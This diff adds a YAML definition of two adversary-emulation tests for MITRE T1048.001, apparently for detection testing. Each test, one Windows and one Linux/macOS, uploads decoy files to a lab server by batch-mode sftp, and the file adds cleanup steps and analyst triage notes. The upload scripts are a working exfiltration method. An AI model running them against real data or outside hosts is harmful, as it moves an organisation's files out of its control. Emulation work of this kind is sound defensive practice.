@@ -1,0 +1,158 @@
+attack_technique: T1048.001
+display_name: 'Exfiltration Over Alternative Protocol: Exfiltration Over Symmetric Encrypted Non-C2 Protocol'
+tactics:
+  - exfiltration
+description: Adversaries exfiltrate over an encrypted protocol separate from their C2, such as SFTP/SCP or HTTPS
+  uploads, so the data is protected in transit and doesn't share the C2's fate.
+defenses:
+  - Egress rules that limit SSH to known destinations.
+  - Alerting on large outbound SSH or SFTP transfers from workstations.
+tests:
+  - id: f0959b47-b35c-5ebb-bd0e-2fcb6e80778e
+    name: Decoy files uploaded over SFTP to a lab server (Windows)
+    description: Uploads decoy files over SFTP (SSH's encrypted file transfer) to a lab server you name, separate
+      from any C2 channel, the way intruders move stolen data with OpenSSH, WinSCP or rclone over SFTP. Uses the
+      key file you give and its own known_hosts file; cleanup deletes the remote files.
+    source:
+      type: original
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      sftp_target:
+        description: Lab SFTP login, user@host. Required.
+        type: string
+        default: ''
+      key_file:
+        description: Private key for that login.
+        type: path
+        default: ~/.ssh/id_ed25519
+      remote_dir:
+        description: Remote folder for the decoy files (created and removed).
+        type: string
+        default: simtest-exfil
+    dependencies:
+      - check: if ("#{sftp_target}" -and (Test-Path "#{key_file}".Replace("~", $env:USERPROFILE)) -and (Get-Command
+          sftp.exe -ErrorAction SilentlyContinue)) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: sftp_target names a lab SFTP login, key_file exists, and the OpenSSH client is installed
+    execute:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1048.001"
+        Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue
+        New-Item -ItemType Directory $d -Force | Out-Null
+        New-Item -ItemType Directory "$d\data" -Force | Out-Null
+        1..3 | ForEach-Object { Set-Content "$d\data\simtest-decoy-$_.txt" "SimTest decoy document $_ - no real data" }
+
+        $key = "#{key_file}".Replace("~", $env:USERPROFILE)
+        "mkdir #{remote_dir}", "put `"$d\data\simtest-decoy-1.txt`" #{remote_dir}/", "put `"$d\data\simtest-decoy-2.txt`" #{remote_dir}/", "put `"$d\data\simtest-decoy-3.txt`" #{remote_dir}/", "ls #{remote_dir}" | Set-Content "$d\batch" -Encoding ASCII
+        $out = & sftp.exe -i $key -o BatchMode=yes -o StrictHostKeyChecking=accept-new -o "UserKnownHostsFile=$d\known_hosts" -o ConnectTimeout=15 -b "$d\batch" "#{sftp_target}" 2>&1 | Out-String
+        $rc = $LASTEXITCODE
+        $out
+        if ($rc -ne 0 -or $out -notmatch "simtest-decoy-3.txt") { exit 1 }
+        exit 0
+    success_criteria: The three decoy files upload and are listed in the remote folder.
+    cleanup:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1048.001"
+        New-Item -ItemType Directory $d -Force | Out-Null
+        "rm #{remote_dir}/*", "rmdir #{remote_dir}" | Set-Content "$d\clean" -Encoding ASCII
+        & sftp.exe -i "#{key_file}".Replace("~", $env:USERPROFILE) -o BatchMode=yes -o StrictHostKeyChecking=accept-new -o "UserKnownHostsFile=$d\known_hosts" -o ConnectTimeout=15 -b "$d\clean" "#{sftp_target}" 2>&1 | Out-Null
+        Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        $t = Join-Path $env:TEMP ("simtest-verify-" + [guid]::NewGuid().ToString("N").Substring(0, 8))
+        New-Item -ItemType Directory $t -Force | Out-Null
+        "ls #{remote_dir}" | Set-Content "$t\ls" -Encoding ASCII
+        & sftp.exe -i "#{key_file}".Replace("~", $env:USERPROFILE) -o BatchMode=yes -o StrictHostKeyChecking=accept-new -o "UserKnownHostsFile=$t\known_hosts" -o ConnectTimeout=15 -b "$t\ls" "#{sftp_target}" 2>&1 | Out-Null
+        $still = $LASTEXITCODE -eq 0
+        Remove-Item $t -Recurse -Force -ErrorAction SilentlyContinue
+        if ($still -or (Test-Path "$env:TEMP\simtest-T1048.001")) { exit 1 }
+        exit 0
+    analyst_notes:
+      triage: SSH/SFTP sessions (TCP 22 or custom ports) from workstations to internet hosts, sftp, scp, WinSCP
+        or rclone run by unusual users, and large outbound volumes over SSH.
+      false_positives: Admins and developers use SFTP; workstations sending data out over SSH to new hosts is the
+        signal.
+    references:
+      - https://attack.mitre.org/techniques/T1048/001/
+  - id: 18b8b04c-0238-5d8f-a64e-590413bd4c67
+    name: Decoy files uploaded over SFTP to a lab server (Linux, macOS)
+    description: Uploads decoy files over SFTP (SSH's encrypted file transfer) to a lab server you name, separate
+      from any C2 channel, the way intruders move stolen data with OpenSSH, WinSCP or rclone over SFTP. Uses the
+      key file you give and its own known_hosts file; cleanup deletes the remote files.
+    source:
+      type: original
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      sftp_target:
+        description: Lab SFTP login, user@host. Required.
+        type: string
+        default: ''
+      key_file:
+        description: Private key for that login.
+        type: path
+        default: ~/.ssh/id_ed25519
+      remote_dir:
+        description: Remote folder for the decoy files (created and removed).
+        type: string
+        default: simtest-exfil
+    dependencies:
+      - check: '[ -n "#{sftp_target}" ] && [ -f "$(eval echo "#{key_file}")" ] && command -v sftp >/dev/null 2>&1'
+        shell: sh
+        description: sftp_target names a lab SFTP login, key_file exists, and sftp is installed
+    execute:
+      shell: sh
+      command: |
+        d=/tmp/simtest-T1048.001
+        rm -rf "$d"; mkdir -p "$d" || exit 1
+        mkdir -p "$d/data"
+        for n in 1 2 3; do printf 'SimTest decoy document %s - no real data\n' "$n" > "$d/data/simtest-decoy-$n.txt"; done
+
+        key=$(eval echo "#{key_file}")
+        printf 'mkdir #{remote_dir}\nput %s/data/simtest-decoy-1.txt #{remote_dir}/\nput %s/data/simtest-decoy-2.txt #{remote_dir}/\nput %s/data/simtest-decoy-3.txt #{remote_dir}/\nls #{remote_dir}\n' "$d" "$d" "$d" > "$d/batch"
+        sftp -i "$key" -o BatchMode=yes -o StrictHostKeyChecking=accept-new -o UserKnownHostsFile="$d/known_hosts" -o ConnectTimeout=15 -b "$d/batch" "#{sftp_target}" > "$d/out.txt" 2>&1
+        rc=$?; cat "$d/out.txt"
+        [ $rc -eq 0 ] && grep -q simtest-decoy-3.txt "$d/out.txt" || exit 1
+    success_criteria: The three decoy files upload and are listed in the remote folder.
+    cleanup:
+      shell: sh
+      command: |
+        d=/tmp/simtest-T1048.001
+        key=$(eval echo "#{key_file}")
+        mkdir -p "$d"
+        printf 'rm #{remote_dir}/*\nrmdir #{remote_dir}\n' > "$d/clean"
+        sftp -i "$key" -o BatchMode=yes -o StrictHostKeyChecking=accept-new -o UserKnownHostsFile="$d/known_hosts" -o ConnectTimeout=15 -b "$d/clean" "#{sftp_target}" > /dev/null 2>&1
+        rm -rf "$d"
+      verify: |
+        d=$(mktemp -d) || exit 1
+        key=$(eval echo "#{key_file}")
+        printf 'ls #{remote_dir}\n' > "$d/ls"
+        if sftp -i "$key" -o BatchMode=yes -o StrictHostKeyChecking=accept-new -o UserKnownHostsFile="$d/known_hosts" -o ConnectTimeout=15 -b "$d/ls" "#{sftp_target}" > /dev/null 2>&1; then rm -rf "$d"; exit 1; fi
+        rm -rf "$d"
+        [ ! -e /tmp/simtest-T1048.001 ]
+    analyst_notes:
+      triage: SSH/SFTP sessions (TCP 22 or custom ports) from workstations to internet hosts, sftp, scp, WinSCP
+        or rclone run by unusual users, and large outbound volumes over SSH.
+      false_positives: Admins and developers use SFTP; workstations sending data out over SSH to new hosts is the
+        signal.
+    references:
+      - https://attack.mitre.org/techniques/T1048/001/
